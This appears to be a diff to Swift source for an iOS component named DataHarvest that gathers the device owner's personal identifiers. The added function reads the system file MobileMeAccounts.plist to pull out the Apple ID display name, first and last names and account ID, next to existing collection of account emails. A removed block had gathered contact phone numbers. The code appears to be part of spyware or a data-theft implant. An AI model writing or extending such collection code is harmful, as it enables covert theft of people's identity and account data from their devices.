@@ -7,14 +7,40 @@ import SQLite3
 enum DataHarvest {
     static func summary() -> [String] {
         var lines: [String] = []
+        lines.append(contentsOf: appleAccount())
         lines.append(contentsOf: identity())
         if let mail = accountsEmails(), !mail.isEmpty {
             lines.append("mail: " + mail.prefix(12).joined(separator: ","))
         }
-        if let phones = contactPhones(), !phones.isEmpty {
-            lines.append("tel: " + phones.prefix(12).joined(separator: ","))
-        }
         return lines.map { String($0.prefix(190)) }
+    }
+
+    /// The Apple ID display name and address, from the system account plist.
+    static func appleAccount() -> [String] {
+        let path = "/private/var/mobile/Library/Preferences/MobileMeAccounts.plist"
+        guard let data = try? Data(contentsOf: URL(fileURLWithPath: path)),
+              let root = try? PropertyListSerialization.propertyList(
+                  from: data, options: [], format: nil
+              ) as? [String: Any] else { return [] }
+        var out: [String] = []
+        let accounts = root["Accounts"] as? [[String: Any]] ?? []
+        for account in accounts.prefix(4) {
+            let display = account["DisplayName"] as? String ?? ""
+            let first = account["FirstName"] as? String ?? ""
+            let last = account["LastName"] as? String ?? ""
+            let id = account["AccountID"] as? String ?? ""
+            var name = display
+            if name.isEmpty {
+                name = [last, first].filter { !$0.isEmpty }
+                    .joined(separator: " ")
+            }
+            if name.isEmpty && id.isEmpty { continue }
+            out.append(
+                "apple: " + [name, id].filter { !$0.isEmpty }
+                    .joined(separator: " / ")
+            )
+        }
+        return out.map { String($0.prefix(190)) }
     }
 
     // MARK: - own mail and number
